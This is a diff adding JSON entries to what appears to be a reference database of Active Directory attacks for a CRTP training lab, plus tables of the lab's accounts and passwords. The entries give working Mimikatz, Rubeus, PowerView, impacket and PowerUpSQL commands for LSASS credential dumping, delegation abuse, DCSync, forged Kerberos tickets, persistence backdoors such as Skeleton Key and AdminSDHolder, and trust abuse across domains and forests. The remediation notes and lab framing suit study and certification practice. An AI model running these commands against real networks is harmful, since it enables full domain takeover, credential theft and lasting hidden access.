+      }
+    },
+    {
+      "id": "CRTP-11",
+      "canonicalId": "CANON-crtp-11-credential-theft-steal-the-da-session-on-srv-01",
+      "context": "report",
+      "finding": "f11",
+      "title": "Credential theft — steal the DA session on SRV-01",
+      "label": "Credential theft — steal the DA session on SRV-01",
+      "kind": "code",
+      "description": "SRV-01 runs a logon session as srvadmin , a Domain Admin. Once you are local admin on SRV-01, dump LSASS to recover its credentials.",
+      "code": "Find-DomainUserLocation -UserGroupIdentity 'Domain Admins'   # srvadmin on SRV-01\n\n# As local admin on SRV-01:\n.\\SafetyKatz.exe \"sekurlsa::logonpasswords\" \"exit\"\n# or:\nInvoke-Mimikatz -Command '\"sekurlsa::logonpasswords\"'",
+      "meta": "Phase 4 · srvadmin (Domain Admin) has a live session on SRV-01",
+      "impact": "Domain Admin credentials → DCSync / full domain.",
+      "remediation": "Credential Guard, LSA protection (RunAsPPL), no interactive DA logons on member servers.",
+      "technicalDetails": {
+        "prerequisites": "Phase 4 · srvadmin (Domain Admin) has a live session on SRV-01 — SRV-01 runs a logon session as srvadmin , a Domain Admin. Once you are local admin on SRV-01, dump LSASS to recover its credentials.",
+        "expected_output": "Impact/result: Domain Admin credentials → DCSync / full domain.",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "# or:"
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f11"
+      }
+    },
+    {
+      "id": "CRTP-12",
+      "canonicalId": "CANON-crtp-12-unconstrained-delegation-printer-bug",
+      "context": "report",
+      "finding": "f12",
+      "title": "Unconstrained delegation + printer bug",
+      "label": "Unconstrained delegation + printer bug",
+      "kind": "code",
+      "description": "A host with unconstrained delegation caches the TGT of anyone who authenticates to it. Coerce the DC to authenticate to SRV-01 (MS-RPRN \"printer bug\"), capture DC-CHILD$ 's TGT, then act as the DC.",
+      "code": "Get-DomainComputer -Unconstrained | select dnshostname    # SRV-01\n\n# On SRV-01 (local admin) - watch for incoming TGTs:\n.\\Rubeus.exe monitor /interval:5 /nowrap\n# Coerce DC-CHILD to authenticate to SRV-01:\n.\\SpoolSample.exe DC-CHILD SRV-01\n# Rubeus captures DC-CHILD$ TGT -> inject it:\n.\\Rubeus.exe ptt /ticket:<base64>\n# Now act as the DC (DCSync - see §14).",
+      "meta": "Phase 5 · SRV-01 has unconstrained delegation",
+      "impact": "Domain controller identity → full domain compromise.",
+      "remediation": "Avoid unconstrained delegation; mark DAs \"sensitive, cannot be delegated\"; disable Print Spooler on DCs.",
+      "technicalDetails": {
+        "prerequisites": "Phase 5 · SRV-01 has unconstrained delegation — A host with unconstrained delegation caches the TGT of anyone who authenticates to it. Coerce the DC to authenticate to SRV-01 (MS-RPRN \"printer bug\"), capture DC-CHILD$ 's TGT, then act as the DC.",
+        "expected_output": "Impact/result: Domain controller identity → full domain compromise.",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "Why: monitor harvests tickets that land on SRV-01; SpoolSample forces DC-CHILD's computer account to connect (printer RPC), leaving its TGT on SRV-01; injecting it lets you impersonate the DC. Kali: printerbug.py / PetitPotam."
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f12"
+      }
+    },
+    {
+      "id": "CRTP-13",
+      "canonicalId": "CANON-crtp-13-constrained-delegation-s4u-svc-sql",
+      "context": "report",
+      "finding": "f13",
+      "title": "Constrained delegation (S4U) — svc-sql",
+      "label": "Constrained delegation (S4U) — svc-sql",
+      "kind": "code",
+      "description": "Having compromised svc-sql (via Kerberoast), you can abuse its constrained delegation to CIFS/DC-CHILD with protocol transition to obtain a ticket to the DC as any user.",
+      "code": "Get-DomainUser -TrustedToAuth | select samaccountname,msds-allowedtodelegateto\n\n.\\Rubeus.exe hash /password:Autumn2026 /user:svc-sql /domain:dollarcorp.moneycorp.local\n.\\Rubeus.exe s4u /user:svc-sql /rc4:<hash> /impersonateuser:Administrator \\\n   /msdsspn:CIFS/dc-child.dollarcorp.moneycorp.local /altservice:HOST,LDAP /ptt\nls \\\\dc-child.dollarcorp.moneycorp.local\\c$",
+      "meta": "Phase 5 · svc-sql → CIFS/DC-CHILD (protocol transition)",
+      "impact": "Administrator access to the DC (file system, and via LDAP → DCSync).",
+      "remediation": "Prefer RBCD; mark sensitive accounts non-delegatable; avoid protocol transition.",
+      "technicalDetails": {
+        "prerequisites": "Phase 5 · svc-sql → CIFS/DC-CHILD (protocol transition) — Having compromised svc-sql (via Kerberoast), you can abuse its constrained delegation to CIFS/DC-CHILD with protocol transition to obtain a ticket to the DC as any user.",
+        "expected_output": "Impact/result: Administrator access to the DC (file system, and via LDAP → DCSync).",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "Why: S4U2Self gets a ticket to svc-sql as Administrator , S4U2Proxy forwards it to the allowed SPN; /altservice lets you request other services (HOST/LDAP → enables DCSync) from the same ticket. Kali: impacket-getST -spn CIFS/dc-child... -impersonate Administrator ."
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f13"
+      }
+    },
+    {
+      "id": "CRTP-14",
+      "canonicalId": "CANON-crtp-14-dcsync",
+      "context": "report",
+      "finding": "f14",
+      "title": "DCSync",
+      "label": "DCSync",
+      "kind": "code",
+      "description": "Accounts with Replicating Directory Changes (All) can ask a DC to replicate secrets — including the krbtgt hash that enables Golden Tickets. You reached appadmin via §5.",
+      "code": "Get-DomainObjectAcl -Identity \"dc=dollarcorp,dc=moneycorp,dc=local\" -ResolveGUIDs |\n  ? {$_.ObjectAceType -match 'Replication-Get'} | select SecurityIdentifier,ObjectAceType\n\n# As appadmin:\nInvoke-Mimikatz -Command '\"lsadump::dcsync /user:dollarcorp\\krbtgt\"'\nInvoke-Mimikatz -Command '\"lsadump::dcsync /user:dollarcorp\\Administrator\"'\n# Kali alternative:\nimpacket-secretsdump dollarcorp/appadmin:'Newp@ss123!'@192.168.56.5 -just-dc",
+      "meta": "Phase 6 · appadmin holds replication rights",
+      "impact": "All domain hashes → Golden Ticket → permanent domain dominance.",
+      "remediation": "Restrict replication rights to DCs only; alert on DsGetNCChanges from non-DC principals.",
+      "technicalDetails": {
+        "prerequisites": "Phase 6 · appadmin holds replication rights — Accounts with Replicating Directory Changes (All) can ask a DC to replicate secrets — including the krbtgt hash that enables Golden Tickets. You reached appadmin via §5.",
+        "expected_output": "Impact/result: All domain hashes → Golden Ticket → permanent domain dominance.",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "# Kali alternative:"
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f14"
+      }
+    },
+    {
+      "id": "CRTP-15",
+      "canonicalId": "CANON-crtp-15-golden-silver-diamond-tickets",
+      "context": "report",
+      "finding": "f15",
+      "title": "Golden / Silver / Diamond tickets",
+      "label": "Golden / Silver / Diamond tickets",
+      "kind": "code",
+      "description": "With the krbtgt hash (Golden) or a service/computer hash (Silver) you forge Kerberos tickets for any identity. Diamond is a stealthier Golden variant that modifies a real TGT.",
+      "code": "Invoke-Mimikatz -Command '\"kerberos::golden /user:Administrator /domain:dollarcorp.moneycorp.local /sid:<domainSID> /krbtgt:<hash> /ptt\"'\n# Kali: impacket-ticketer -nthash <krbtgt> -domain-sid <sid> -domain dollarcorp.moneycorp.local Administrator\n\nInvoke-Mimikatz -Command '\"kerberos::golden /domain:dollarcorp.moneycorp.local /sid:<sid> /target:srv-01.dollarcorp.moneycorp.local /service:cifs /rc4:<srv-01$ hash> /user:Administrator /ptt\"'\n\n.\\Rubeus.exe diamond /krbkey:<krbtgt AES key> /user:studentuser /password:Passw0rd@123 /enctype:aes /ticketuser:Administrator /domain:dollarcorp.moneycorp.local /dc:dc-child.dollarcorp.moneycorp.local /ptt",
+      "meta": "Phase 7 · forged Kerberos tickets",
+      "impact": "Arbitrary identity, long-lived, DA-equivalent access.",
+      "remediation": "Reset krbtgt twice; rotate service/computer passwords; behavioural ticket detection.",
+      "technicalDetails": {
+        "prerequisites": "Phase 7 · forged Kerberos tickets — With the krbtgt hash (Golden) or a service/computer hash (Silver) you forge Kerberos tickets for any identity. Diamond is a stealthier Golden variant that modifies a real TGT.",
+        "expected_output": "Impact/result: Arbitrary identity, long-lived, DA-equivalent access.",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "# Kali: impacket-ticketer -nthash <krbtgt> -domain-sid <sid> -domain dollarcorp.moneycorp.local Administrator"
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f15"
+      }
+    },
+    {
+      "id": "CRTP-16",
+      "canonicalId": "CANON-crtp-16-domain-persistence",
+      "context": "report",
+      "finding": "f16",
+      "title": "Domain persistence",
+      "label": "Domain persistence",
+      "kind": "code",
+      "description": "Why each: Skeleton Key lets any account log in with a master password; DSRM gives a local-DC backdoor; memssp logs credentials; AdminSDHolder re-grants your rights every hour even if removed; the DCSync ACE lets a normal user pull hashes forever.",
+      "code": "# Skeleton Key (master password in LSASS on the DC):\nInvoke-Mimikatz -Command '\"misc::skeleton\"' -ComputerName dc-child\n# DSRM (dump + enable the DSRM admin for network logon):\nInvoke-Mimikatz -Command '\"lsadump::sam\"' -ComputerName dc-child\n# Custom SSP (persistent credential logger):\nInvoke-Mimikatz -Command '\"misc::memssp\"'\n# AdminSDHolder (rights re-applied to protected groups hourly):\nAdd-DomainObjectAcl -TargetIdentity 'CN=AdminSDHolder,CN=System,DC=dollarcorp,DC=moneycorp,DC=local' -PrincipalIdentity studentuser -Rights All\n# ACL persistence (grant yourself DCSync):\nAdd-DomainObjectAcl -TargetIdentity 'DC=dollarcorp,DC=moneycorp,DC=local' -PrincipalIdentity studentuser -Rights DCSync",
+      "meta": "Phase 7 · durable backdoors (with DA)",
+      "impact": "",
+      "remediation": "Monitor DC LSASS tampering, DSRM logon behaviour, SSP registration, and AdminSDHolder/domain-root ACL changes.",
+      "technicalDetails": {
+        "prerequisites": "Phase 7 · durable backdoors (with DA)",
+        "expected_output": "Why each: Skeleton Key lets any account log in with a master password; DSRM gives a local-DC backdoor; memssp logs credentials; AdminSDHolder re-grants your rights every hour even if removed; the DCSync ACE lets a normal user pull hashes forever.",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "Use the alternate Windows/Kali path preserved in the same CRTP finding when present; otherwise keep the source sequence unchanged."
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f16"
+      }
+    },
+    {
+      "id": "CRTP-17",
+      "canonicalId": "CANON-crtp-17-cross-domain-child-parent-sid-history",
+      "context": "report",
+      "finding": "f17",
+      "title": "Cross-domain — child → parent (SID history)",
+      "label": "Cross-domain — child → parent (SID history)",
+      "kind": "code",
+      "description": "Inside one forest, SID filtering is not applied between parent and child. Forge a Golden Ticket in dollarcorp and inject the Enterprise Admins SID ( -519 ) into SID history — the root DC honours it.",
+      "code": "Get-DomainSID                                   # child SID\nGet-DomainSID -Domain moneycorp.local           # root SID (for -519)\nGet-DomainTrust                                  # confirm ParentChild\n\nInvoke-Mimikatz -Command '\"kerberos::golden /user:Administrator /domain:dollarcorp.moneycorp.local /sid:<childSID> /krbtgt:<child krbtgt hash> /sids:<rootSID>-519 /ptt\"'\nls \\\\dc-root.moneycorp.local\\c$\nInvoke-Mimikatz -Command '\"lsadump::dcsync /domain:moneycorp.local /user:moneycorp\\Administrator\"'",
+      "meta": "Phase 8 · dollarcorp DA → Enterprise Admin on moneycorp",
+      "impact": "Enterprise Admin across the entire forest.",
+      "remediation": "Treat the forest as one security boundary; protect every domain's krbtgt; enable SID filtering where supported.",
+      "technicalDetails": {
+        "prerequisites": "Phase 8 · dollarcorp DA → Enterprise Admin on moneycorp — Inside one forest, SID filtering is not applied between parent and child. Forge a Golden Ticket in dollarcorp and inject the Enterprise Admins SID ( -519 ) into SID history — the root DC honours it.",
+        "expected_output": "Impact/result: Enterprise Admin across the entire forest.",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "Why: /sids: -519 adds Enterprise Admins to the forged ticket's SID history; because intra-forest trust doesn't filter it, you gain EA over the whole forest. Kali: impacket-ticketer ... -extra-sid -519 ."
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f17"
+      }
+    },
+    {
+      "id": "CRTP-18",
+      "canonicalId": "CANON-crtp-18-cross-forest-moneycorp-eurocorp",
+      "context": "report",
+      "finding": "f18",
+      "title": "Cross-forest — moneycorp → eurocorp",
+      "label": "Cross-forest — moneycorp → eurocorp",
+      "kind": "code",
+      "description": "A forest trust links moneycorp and eurocorp. SID filtering applies across forests (so arbitrary SID-history injection is blocked), but you can still abuse the trust key, Kerberoast across it, and use seeded foreign access.",
+      "code": "# On DC-ROOT (as EA):\nInvoke-Mimikatz -Command '\"lsadump::trust /patch\"'\nInvoke-Mimikatz -Command '\"kerberos::golden /user:Administrator /domain:moneycorp.local /sid:<rootSID> /rc4:<forest trust key> /service:krbtgt /target:eurocorp.local /ticket:ff.kirbi\"'\n.\\Rubeus.exe asktgs /ticket:ff.kirbi /service:CIFS/dc-forest.eurocorp.local /ptt\n\n.\\Rubeus.exe kerberoast /domain:eurocorp.local /user:svc-euro /nowrap\n# Kali: impacket-GetUserSPNs eurocorp.local/studentuser:'Passw0rd@123' -target-domain eurocorp.local -dc-ip 192.168.56.7 -request\n\nGet-DomainForeignGroupMember -Domain eurocorp.local    # studentuser in EuroResources\n# studentuser has GenericAll over eurocorp\\svc-euro:\nSet-DomainUserPassword -Identity svc-euro -AccountPassword (ConvertTo-SecureString 'Euro123!' -AsPlainText -Force) -Domain eurocorp.local",
+      "meta": "Phase 9 · two-way forest trust; svc-euro, EuroResources, cross-forest ACL",
+      "impact": "Authenticated access into the trusting forest; control of eurocorp accounts.",
+      "remediation": "Selective authentication on trusts; audit foreign security principals and cross-forest ACLs; strong SPN passwords in every forest.",
+      "technicalDetails": {
+        "prerequisites": "Phase 9 · two-way forest trust; svc-euro, EuroResources, cross-forest ACL — A forest trust links moneycorp and eurocorp. SID filtering applies across forests (so arbitrary SID-history injection is blocked), but you can still abuse the trust key, Kerberoast across it, and use seeded foreign access.",
+        "expected_output": "Impact/result: Authenticated access into the trusting forest; control of eurocorp accounts.",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "# Kali: impacket-GetUserSPNs eurocorp.local/studentuser:'Passw0rd@123' -target-domain eurocorp.local -dc-ip 192.168.56.7 -request"
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f18"
+      }
+    },
+    {
+      "id": "CRTP-19",
+      "canonicalId": "CANON-crtp-19-sql-server-trust-abuse",
+      "context": "report",
+      "finding": "f19",
+      "title": "SQL Server trust abuse",
+      "label": "SQL Server trust abuse",
+      "kind": "code",
+      "description": "SRV-01 runs SQL with xp_cmdshell enabled, giving OS command execution, and linked servers allow query execution across instances.",
+      "code": "Import-Module .\\PowerUpSQL.ps1\nGet-SQLInstanceDomain | Get-SQLServerInfo        # find SQL via SPNs\nInvoke-SQLAudit -Instance srv-01\\SQLEXPRESS      # misconfigs\nGet-SQLServerLinkCrawl -Instance srv-01\\SQLEXPRESS   # follow DB links\n\n# OS command via xp_cmdshell:\nInvoke-SQLOSCmd -Instance srv-01\\SQLEXPRESS -Command \"whoami\" -RawResults\n# Kali:\nimpacket-mssqlclient dollarcorp/studentuser:'Passw0rd@123'@192.168.56.21 -windows-auth\nSQL> enable_xp_cmdshell\nSQL> xp_cmdshell whoami\n# Execute across a linked server:\nGet-SQLServerLinkCrawl -Instance srv-01\\SQLEXPRESS -Query \"exec master..xp_cmdshell 'whoami'\"",
+      "meta": "Phase 10 · SRV-01\\SQLEXPRESS (xp_cmdshell + links)",
+      "impact": "Code execution on the SQL host and across trusted DB links.",
+      "remediation": "Disable xp_cmdshell ; least-privilege SQL service accounts; remove unnecessary linked servers.",
+      "technicalDetails": {
+        "prerequisites": "Phase 10 · SRV-01\\SQLEXPRESS (xp_cmdshell + links) — SRV-01 runs SQL with xp_cmdshell enabled, giving OS command execution, and linked servers allow query execution across instances.",
+        "expected_output": "Impact/result: Code execution on the SQL host and across trusted DB links.",
+        "error_handling": "If the expected lab state is not reached, re-run this finding's enumeration block and confirm the documented identity, host and Kerberos/session context before continuing.",
+        "alternatives": "# Kali: · impacket-mssqlclient dollarcorp/studentuser:'Passw0rd@123'@192.168.56.21 -windows-auth"
+      },
+      "source": {
+        "file": "data/crtp/04-crtp-detailed-report.html",
+        "blob": "0bf45937743ba08f503fab35962967dec52b5e3c",
+        "anchor": "f19"
+      }
+    },
+    {
+      "id": "CRTP-ENV-01",
+      "canonicalId": "CANON-crtp-env-01-lab-topology-trust-map",
+      "context": "environment",
+      "finding": "topology",
+      "title": "Lab topology & trust map",
+      "label": "Lab topology & trust map",
+      "kind": "procedure",
+      "description": "Native PwnRef reference for the two-forest CRTP topology, hosts and planted attack surface.",
+      "code": "Forest root: moneycorp.local — DC-ROOT 192.168.56.6\nChild domain: dollarcorp.moneycorp.local — DC-CHILD 192.168.56.5\nMember server: SRV-01 192.168.56.21 — SQL + unconstrained delegation\nFoothold workstation: WS-01 192.168.56.20 — studentuser\nTrusting forest: eurocorp.local — DC-FOREST 192.168.56.7\nTrusts: moneycorp ↔ dollarcorp parent-child (two-way); moneycorp ↔ eurocorp forest trust (two-way)\nPlanted surface: Kerberoast · AS-REP · unconstrained/constrained/RBCD delegation · ACL · DCSync · GPO · gMSA · LAPS",
+      "meta": "",
+      "impact": "",
+      "remediation": "",
+      "technicalDetails": {
+        "prerequisites": "Use these values only with the isolated CRTP lab defined by the owner-provided infrastructure source.",
+        "expected_output": "The topology should resolve to the three DC/member/workstation roles and the two documented trust relationships.",
+        "error_handling": "If a value differs in the running lab, treat the current VM/lab configuration as authoritative instead of assuming the copied reference is current.",
+        "alternatives": "Use the preserved infrastructure source and vmware/00-Lab-Config.ps1 to reconcile changed lab values."
+      },
+      "source": {
+        "file": "data/crtp/05-infra-and-accounts.html",
+        "blob": "c62228bc2d134d7599b1ba79c6ed9018b7b6ec7b",
+        "anchor": "topology"
+      }
+    },
+    {
+      "id": "CRTP-ENV-02",
+      "canonicalId": "CANON-crtp-env-02-dollarcorp-accounts-credentials",
+      "context": "environment",
+      "finding": "dollarcorp-accounts",
+      "title": "dollarcorp accounts & credentials",
+      "label": "dollarcorp accounts & credentials",
+      "kind": "procedure",
+      "description": "Child-domain account, password and role reference used throughout the attack walkthrough.",
+      "code": "Account | Password | Role / why it matters\ndollarcorp\\Administrator | TESTtest1234 | Domain Admin (the goal for this domain)\ndollarcorp\\studentuser | Passw0rd@123 | Your foothold — low-priv; GenericAll over appadmin, GenericWrite over WS-01, LAPS read, GPO edit, foreign member of eurocorp\\EuroResources\ndollarcorp\\appadmin | Winter2026 | Mid-tier target — holds domain replication rights → DCSync (reached via studentuser's GenericAll)\ndollarcorp\\svc-web | Summer2026 | Kerberoastable — SPN HTTP/srv-01.dollarcorp.moneycorp.local\ndollarcorp\\svc-sql | Autumn2026 | Constrained delegation to CIFS/DC-CHILD — SPN MSSQLSvc/srv-01:1433 (also Kerberoastable)\ndollarcorp\\aspreuser | Spring2026 | AS-REP roastable (pre-auth disabled)\ndollarcorp\\srvadmin | SrvAdmin#2026! | Domain Admin — a live session runs on SRV-01 (steal via LSASS)\ndollarcorp\\gmsa-web$ | (managed / auto) | gMSA, Domain Admin — password retrievable by studentuser ( ReadGMSAPassword )\nWS-01\\Administrator (local) | L@psP@ss123! | LAPS-managed local admin on WS-01 ( ms-Mcs-AdmPwd ), readable by studentuser\ndollarcorp\\krbtgt | (service account) | Hash recovered via DCSync → Golden Tickets",
+      "meta": "",
+      "impact": "",
+      "remediation": "",
+      "technicalDetails": {
+        "prerequisites": "Use these values only with the isolated CRTP lab defined by the owner-provided infrastructure source.",
+        "expected_output": "The listed foothold, service, privileged, gMSA, LAPS and krbtgt rows should match the isolated lab configuration.",
+        "error_handling": "If a value differs in the running lab, treat the current VM/lab configuration as authoritative instead of assuming the copied reference is current.",
+        "alternatives": "Use the preserved infrastructure source and vmware/00-Lab-Config.ps1 to reconcile changed lab values."
+      },
+      "source": {
+        "file": "data/crtp/05-infra-and-accounts.html",
+        "blob": "c62228bc2d134d7599b1ba79c6ed9018b7b6ec7b",
+        "anchor": "dollarcorp-accounts"
+      }
+    },
+    {
+      "id": "CRTP-ENV-03",
+      "canonicalId": "CANON-crtp-env-03-moneycorp-forest-root-accounts",
+      "context": "environment",
+      "finding": "moneycorp-accounts",
+      "title": "moneycorp forest-root accounts",
+      "label": "moneycorp forest-root accounts",
+      "kind": "procedure",
+      "description": "Forest-root account reference for the Enterprise Admin escalation stage.",
+      "code": "Account | Password | Role\nmoneycorp\\Administrator | TESTtest1234 | Enterprise Admin / forest-root Domain Admin (final goal — reached via SID-history from dollarcorp)\nmoneycorp\\krbtgt | (service account) | Root-domain krbtgt",
+      "meta": "",
+      "impact": "",
+      "remediation": "",
+      "technicalDetails": {
+        "prerequisites": "Use these values only with the isolated CRTP lab defined by the owner-provided infrastructure source.",
+        "expected_output": "The moneycorp Administrator and krbtgt rows should match the forest-root lab configuration.",
+        "error_handling": "If a value differs in the running lab, treat the current VM/lab configuration as authoritative instead of assuming the copied reference is current.",
+        "alternatives": "Use the preserved infrastructure source and vmware/00-Lab-Config.ps1 to reconcile changed lab values."
+      },
+      "source": {
+        "file": "data/crtp/05-infra-and-accounts.html",
+        "blob": "c62228bc2d134d7599b1ba79c6ed9018b7b6ec7b",
+        "anchor": "moneycorp-accounts"
+      }
+    },
+    {
+      "id": "CRTP-ENV-04",
+      "canonicalId": "CANON-crtp-env-04-eurocorp-trusting-forest-accounts",
+      "context": "environment",
+      "finding": "eurocorp-accounts",
+      "title": "eurocorp trusting-forest accounts",
+      "label": "eurocorp trusting-forest accounts",
+      "kind": "procedure",
+      "description": "Trusting-forest account reference for cross-forest Kerberoasting and ACL/trust exercises.",
+      "code": "Account | Password | Role\neurocorp\\Administrator | TESTtest1234 | Forest Domain Admin\neurocorp\\svc-euro | Winter2026 | Cross-forest Kerberoastable — SPN MSSQLSvc/dc-forest.eurocorp.local:1433 ; studentuser has GenericAll over it",
+      "meta": "",
+      "impact": "",
+      "remediation": "",
+      "technicalDetails": {
+        "prerequisites": "Use these values only with the isolated CRTP lab defined by the owner-provided infrastructure source.",
+        "expected_output": "The eurocorp Administrator and svc-euro rows should match the trusting-forest lab configuration.",
+        "error_handling": "If a value differs in the running lab, treat the current VM/lab configuration as authoritative instead of assuming the copied reference is current.",
+        "alternatives": "Use the preserved infrastructure source and vmware/00-Lab-Config.ps1 to reconcile changed lab values."
+      },
+      "source": {
+        "file": "data/crtp/05-infra-and-accounts.html",
+        "blob": "c62228bc2d134d7599b1ba79c6ed9018b7b6ec7b",
+        "anchor": "eurocorp-accounts"
+      }
+    },
+    {
+      "id": "CRTP-ENV-05",
+      "canonicalId": "CANON-crtp-env-05-employee-users-bloodhound-acl-edges",
+      "context": "environment",
+      "finding": "employee-users",
+      "title": "Employee users & BloodHound ACL edges",
+      "label": "Employee users & BloodHound ACL edges",
+      "kind": "procedure",
+      "description": "Directory-realism accounts plus seeded ACL relationships used for graph analysis.",
+      "code": "Account | Password | Role / why it matters\ndollarcorp\\Administrator | TESTtest1234 | Domain Admin (the goal for this domain)\ndollarcorp\\studentuser | Passw0rd@123 | Your foothold — low-priv; GenericAll over appadmin, GenericWrite over WS-01, LAPS read, GPO edit, foreign member of eurocorp\\EuroResources\ndollarcorp\\appadmin | Winter2026 | Mid-tier target — holds domain replication rights → DCSync (reached via studentuser's GenericAll)\ndollarcorp\\svc-web | Summer2026 | Kerberoastable — SPN HTTP/srv-01.dollarcorp.moneycorp.local\ndollarcorp\\svc-sql | Autumn2026 | Constrained delegation to CIFS/DC-CHILD — SPN MSSQLSvc/srv-01:1433 (also Kerberoastable)\ndollarcorp\\aspreuser | Spring2026 | AS-REP roastable (pre-auth disabled)\ndollarcorp\\srvadmin | SrvAdmin#2026! | Domain Admin — a live session runs on SRV-01 (steal via LSASS)\ndollarcorp\\gmsa-web$ | (managed / auto) | gMSA, Domain Admin — password retrievable by studentuser ( ReadGMSAPassword )\nWS-01\\Administrator (local) | L@psP@ss123! | LAPS-managed local admin on WS-01 ( ms-Mcs-AdmPwd ), readable by studentuser\ndollarcorp\\krbtgt | (service account) | Hash recovered via DCSync → Golden Tickets\n\nHelpdesk (members jgarcia, mpatel) is nested into IT ; Helpdesk → GenericAll → IT ; jgarcia → WriteDacl → lkim ; achen ∈ SQLAdmins .",
+      "meta": "",
+      "impact": "",
+      "remediation": "",
+      "technicalDetails": {
+        "prerequisites": "Use these values only with the isolated CRTP lab defined by the owner-provided infrastructure source.",
+        "expected_output": "The 24 users, shared lab password and documented Helpdesk/IT/WriteDacl/SQLAdmins edges should be present.",
+        "error_handling": "If a value differs in the running lab, treat the current VM/lab configuration as authoritative instead of assuming the copied reference is current.",
+        "alternatives": "Use the preserved infrastructure source and vmware/00-Lab-Config.ps1 to reconcile changed lab values."
+      },
+      "source": {
+        "file": "data/crtp/05-infra-and-accounts.html",
+        "blob": "c62228bc2d134d7599b1ba79c6ed9018b7b6ec7b",
+        "anchor": "employee-users"
+      }
+    },
+    {
+      "id": "CRTP-ENV-06",
+      "canonicalId": "CANON-crtp-env-06-privileged-group-membership-password-state-note",
+      "context": "environment",
+      "finding": "privileged-groups",
+      "title": "Privileged group membership & password-state note",
+      "label": "Privileged group membership & password-state note",
+      "kind": "procedure",
+      "description": "Privileged membership and the source's note about credentials that deliberately change during the walkthrough.",
+      "code": "Group | Domain | Members\nDomain Admins | dollarcorp | Administrator , srvadmin , gmsa-web$\nEnterprise Admins | moneycorp | Administrator\nEuroResources | eurocorp | dollarcorp\\studentuser (foreign security principal)\nIT ← Helpdesk | dollarcorp | Helpdesk nested in IT; Helpdesk: jgarcia, mpatel\nSQLAdmins | dollarcorp | achen\n\nappadmin starts as Winter2026 ; the ACL-abuse walkthrough resets it to Newp@ss123! . Service passwords are deliberately weak so Kerberoast/AS-REP cracking works. All values come from vmware/00-Lab-Config.ps1 — edit there to change them.",
+      "meta": "",
+      "impact": "",
+      "remediation": "",
+      "technicalDetails": {
+        "prerequisites": "Use these values only with the isolated CRTP lab defined by the owner-provided infrastructure source.",
+        "expected_output": "Membership should show dollarcorp Domain Admins, moneycorp Enterprise Admins, EuroResources, nested IT/Helpdesk and SQLAdmins as documented.",
+        "error_handling": "If a value differs in the running lab, treat the current VM/lab configuration as authoritative instead of assuming the copied reference is current.",
+        "alternatives": "Use the preserved infrastructure source and vmware/00-Lab-Config.ps1 to reconcile changed lab values."
+      },
+      "source": {
+        "file": "data/crtp/05-infra-and-accounts.html",
+        "blob": "c62228bc2d134d7599b1ba79c6ed9018b7b6ec7b",
+        "anchor": "privileged-groups"
+      }
+    }
+  ]
+}
